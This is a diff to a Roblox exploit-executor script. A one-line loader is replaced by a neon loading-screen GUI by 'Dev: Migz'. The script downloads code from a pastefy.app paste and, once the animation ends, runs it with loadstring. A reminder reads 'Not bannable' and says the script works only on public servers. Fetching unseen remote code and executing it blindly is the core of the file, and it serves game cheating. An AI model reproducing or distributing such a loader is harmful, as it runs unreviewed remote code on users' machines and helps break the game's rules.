@@ -1,1 +1,173 @@
-loadstring(game:HttpGet("https://pastefy.app/m8cjd3rO/raw"))()
+--[[
+    Neon Arc Loading Screen with Pastefy Script Execution
+    Dev: Migz
+    - Duration: 6 seconds
+    - Atomic neon rings background
+    - Neon arc loading ring
+    - Bottom-left Dev tag
+    - Animated reminder text
+    - Runs Pastefy script after loading
+--]]
+
+local TweenService = game:GetService("TweenService")
+local DURATION = 6 -- seconds
+
+-- === Fetch Pastefy script immediately ===
+local pastefyCode
+task.spawn(function()
+    local success, code = pcall(function()
+        return game:HttpGet("https://pastefy.app/m8cjd3rO/raw")
+    end)
+    if success then
+        pastefyCode = code
+    else
+        warn("Failed to load Pastefy script!")
+    end
+end)
+
+-- === GUI Setup ===
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Parent = game.CoreGui
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+-- Background
+local Background = Instance.new("Frame")
+Background.Parent = ScreenGui
+Background.Size = UDim2.new(1, 0, 1, 0)
+Background.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+Background.BackgroundTransparency = 0.1
+
+-- === Function to create rotating atomic rings ===
+local function CreateAtomicRing(size, color, speed, reverse)
+	local ring = Instance.new("ImageLabel")
+	ring.Parent = Background
+	ring.AnchorPoint = Vector2.new(0.5, 0.5)
+	ring.Position = UDim2.new(0.5, 0, 0.5, 0)
+	ring.Size = UDim2.new(0, size, 0, size)
+	ring.BackgroundTransparency = 1
+	ring.Image = "rbxassetid://3570695787"
+	ring.ImageColor3 = color
+	ring.ZIndex = 0
+
+	local stroke = Instance.new("UIStroke")
+	stroke.Parent = ring
+	stroke.Color = color
+	stroke.Thickness = 2
+	stroke.Transparency = 0.2
+
+	task.spawn(function()
+		while ring.Parent do
+			local tween = TweenService:Create(ring, TweenInfo.new(speed, Enum.EasingStyle.Linear), {
+				Rotation = ring.Rotation + (reverse and -360 or 360)
+			})
+			tween:Play()
+			tween.Completed:Wait()
+		end
+	end)
+end
+
+-- Background atomic rings
+CreateAtomicRing(500, Color3.fromRGB(0, 255, 255), 12, false)
+CreateAtomicRing(380, Color3.fromRGB(255, 0, 255), 9, true)
+CreateAtomicRing(260, Color3.fromRGB(0, 255, 128), 7, false)
+
+-- === Arc loading ring ===
+local Arc = Instance.new("ImageLabel")
+Arc.Parent = Background
+Arc.AnchorPoint = Vector2.new(0.5, 0.5)
+Arc.Position = UDim2.new(0.5, 0, 0.5, 0)
+Arc.Size = UDim2.new(0, 120, 0, 120)
+Arc.BackgroundTransparency = 1
+Arc.Image = "rbxassetid://6026663699" -- Arc-shaped wedding ring
+Arc.ImageColor3 = Color3.fromRGB(0, 255, 255)
+Arc.ZIndex = 5
+
+local UIStroke = Instance.new("UIStroke")
+UIStroke.Parent = Arc
+UIStroke.Thickness = 3
+UIStroke.Color = Color3.fromRGB(0, 255, 255)
+UIStroke.Transparency = 0.2
+
+-- === Loading text ===
+local TextLabel = Instance.new("TextLabel")
+TextLabel.Parent = Background
+TextLabel.AnchorPoint = Vector2.new(0.5, 0)
+TextLabel.Position = UDim2.new(0.5, 0, 0.65, 0)
+TextLabel.Size = UDim2.new(0, 300, 0, 50)
+TextLabel.BackgroundTransparency = 1
+TextLabel.TextColor3 = Color3.fromRGB(0, 255, 255)
+TextLabel.Font = Enum.Font.GothamBold
+TextLabel.TextScaled = true
+TextLabel.Text = "Loading..."
+TextLabel.ZIndex = 5
+
+-- === Dev tag bottom-left ===
+local DevLabel = Instance.new("TextLabel")
+DevLabel.Parent = Background
+DevLabel.AnchorPoint = Vector2.new(0, 1)
+DevLabel.Position = UDim2.new(0, 10, 1, -10)
+DevLabel.Size = UDim2.new(0, 200, 0, 30)
+DevLabel.BackgroundTransparency = 1
+DevLabel.TextColor3 = Color3.fromRGB(255, 255, 0)
+DevLabel.Font = Enum.Font.GothamSemibold
+DevLabel.TextScaled = true
+DevLabel.Text = "Dev: Migz"
+DevLabel.ZIndex = 5
+
+-- === Reminder message ===
+local Reminder = Instance.new("TextLabel")
+Reminder.Parent = Background
+Reminder.AnchorPoint = Vector2.new(0.5, 1)
+Reminder.Position = UDim2.new(0.5, 0, 1, -10)
+Reminder.Size = UDim2.new(0, 500, 0, 30)
+Reminder.BackgroundTransparency = 1
+Reminder.TextColor3 = Color3.fromRGB(255, 85, 85)
+Reminder.Font = Enum.Font.GothamBold
+Reminder.TextScaled = true
+Reminder.Text = "🚨 Reminder: Rejoin if still not working • Not bannable • Script only works on public servers 🚨"
+Reminder.ZIndex = 5
+
+-- Animate reminder flashing
+task.spawn(function()
+	while Reminder.Parent do
+		TweenService:Create(Reminder, TweenInfo.new(0.5), {TextTransparency = 0.3}):Play()
+		task.wait(0.5)
+		TweenService:Create(Reminder, TweenInfo.new(0.5), {TextTransparency = 0}):Play()
+		task.wait(0.5)
+	end
+end)
+
+-- === Rotate arc during loading ===
+task.spawn(function()
+	local startTime = tick()
+	while tick() - startTime < DURATION do
+		Arc.Rotation = (tick() * 180) % 360
+		task.wait()
+	end
+end)
+
+-- === Fade out & run Pastefy script ===
+task.delay(DURATION, function()
+	local fadeTween = TweenService:Create(Background, TweenInfo.new(1), {BackgroundTransparency = 1})
+	fadeTween:Play()
+
+	for _, obj in pairs(Background:GetDescendants()) do
+		if obj:IsA("ImageLabel") then
+			TweenService:Create(obj, TweenInfo.new(1), {ImageTransparency = 1}):Play()
+		elseif obj:IsA("TextLabel") then
+			TweenService:Create(obj, TweenInfo.new(1), {TextTransparency = 1}):Play()
+		elseif obj:IsA("UIStroke") then
+			TweenService:Create(obj, TweenInfo.new(1), {Transparency = 1}):Play()
+		end
+	end
+
+	fadeTween.Completed:Wait()
+	ScreenGui:Destroy()
+
+	if pastefyCode and not getgenv()._PastefyLoaded then
+		getgenv()._PastefyLoaded = true
+		loadstring(pastefyCode)()
+	else
+		warn("Pastefy script not loaded in time.")
+	end
